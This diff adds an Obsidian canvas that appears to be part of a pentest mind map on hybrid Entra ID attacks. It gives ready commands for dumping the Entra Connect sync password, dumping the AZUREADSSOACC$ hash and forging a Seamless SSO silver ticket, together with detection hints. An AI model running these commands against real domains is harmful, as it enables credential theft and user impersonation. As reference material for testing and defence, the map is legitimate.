@@ -1,0 +1,25 @@
+{
+	"nodes":[
+		{"id":"abe42e8da773ce94","type":"text","text":"# 🛠️ Entra Connect server\n\n>[!info] Theory\n>- https://hideandsec.sh/books/cheatsheets-82c/page/active-directory/\n\n>[!example] Tools\n>- [NetExec](https://github.com/Pennyw0rth/NetExec)\n\n```shell\n# Dump the sync account password (local admin on the Entra Connect server)\n🕷️ nxc smb \"$target_ip\" -u \"$user\" -p \"$password\" -M msol\n```\n\n>[!tip] Detection\n>- Access to the ADSync database","x":-800,"y":0,"width":1300,"height":460},
+		{"id":"b862ef856529be6f","type":"text","text":"# DCSYNC","x":640,"y":205,"width":335,"height":50,"color":"#324bff"},
+		{"id":"0b2b5bfe9b3b0a4f","type":"text","text":"# 🛠️ Seamless SSO silver ticket\n\n>[!info] Theory\n>- https://learn.microsoft.com/en-us/entra/identity/hybrid/connect/how-to-connect-sso-how-it-works\n\n>[!example] Tools\n>- [Impacket](https://github.com/fortra/impacket)\n\n```shell\n# Hash of the AZUREADSSOACC computer account (needs DCSync)\n🟣 secretsdump.py -just-dc-user 'AZUREADSSOACC$' \"$domain\"/\"$user\":\"$password\"@\"$dc_ip\"\n🟣 ticketer.py -nthash \"$nt_hash\" -domain-sid \"$domain_sid\" -domain \"$domain\" -spn HTTP/autologon.microsoftazuread-sso.com \"$target_user\"\n```\n\n>[!tip] Detection\n>- Entra sign-ins through Seamless SSO from unusual locations","x":-800,"y":540,"width":1300,"height":508},
+		{"id":"28dd000136fa18a8","type":"text","text":"# 🛠️ Cloud Kerberos trust\n\n>[!info] Theory\n>- https://learn.microsoft.com/en-us/entra/identity/authentication/howto-authentication-passwordless-security-key-on-premises\n\nThe AzureADKerberos RODC object links Entra and AD. Check which accounts it may replicate.\n\n>[!tip] Detection\n>- Use of the krbtgt_AzureAD account","x":-800,"y":1128,"width":1300,"height":340},
+		{"id":"f8ba6cf72a41bb2b","type":"group","x":-2000,"y":-80,"width":3240,"height":1628,"label":"HYBRID ENTRA ID","color":"#2f4f4f"},
+		{"id":"1ae7cc66560b31be","type":"text","text":"# HYBRID ENTRA ID","x":-1900,"y":709,"width":480,"height":60,"color":"#2f4f4f"},
+		{"id":"f819754b23f72c3b","type":"group","x":-3320,"y":354,"width":1080,"height":760,"label":"NO CREDENTIALS"},
+		{"id":"c96d84ff45706ca6","type":"file","file":"INTERACTIVE-MAP.canvas","x":-3240,"y":434,"width":920,"height":600},
+		{"id":"fc74ca232d8f30c1","type":"group","x":1880,"y":-126,"width":1080,"height":760,"label":"GOT LOCAL ADMIN ACCESS","color":"#e178e1"},
+		{"id":"caa5cb56ef97f4e1","type":"file","file":"ATTACKS/GOT LOCAL ADMIN ACCESS.canvas","x":1960,"y":-46,"width":920,"height":600,"color":"#e178e1"},
+		{"id":"13e2d14c209bdd44","type":"group","x":1880,"y":834,"width":1080,"height":760,"label":"PERMISSIONS ABUSE","color":"#324bff"},
+		{"id":"7654a8bea0bdd69f","type":"file","file":"ATTACKS/PERMISSIONS ABUSE.canvas","x":1960,"y":914,"width":920,"height":600,"color":"#324bff"}
+	],
+	"edges":[
+		{"id":"71df116324bc44f8","fromNode":"abe42e8da773ce94","fromSide":"right","toNode":"b862ef856529be6f","toSide":"left"},
+		{"id":"4d2ccd1968bbaeef","fromNode":"1ae7cc66560b31be","fromSide":"right","toNode":"abe42e8da773ce94","toSide":"left"},
+		{"id":"8d8dbd2abfca7973","fromNode":"1ae7cc66560b31be","fromSide":"right","toNode":"0b2b5bfe9b3b0a4f","toSide":"left"},
+		{"id":"b9698c5bb7addc5f","fromNode":"1ae7cc66560b31be","fromSide":"right","toNode":"28dd000136fa18a8","toSide":"left"},
+		{"id":"7a52ff006b6f828b","fromNode":"c96d84ff45706ca6","fromSide":"right","toNode":"f8ba6cf72a41bb2b","toSide":"left"},
+		{"id":"9ffda0783a361373","fromNode":"f8ba6cf72a41bb2b","fromSide":"right","toNode":"caa5cb56ef97f4e1","toSide":"left","color":"#e178e1"},
+		{"id":"aaf81ad82a8239ca","fromNode":"f8ba6cf72a41bb2b","fromSide":"right","toNode":"7654a8bea0bdd69f","toSide":"left","color":"#324bff"}
+	]
+}
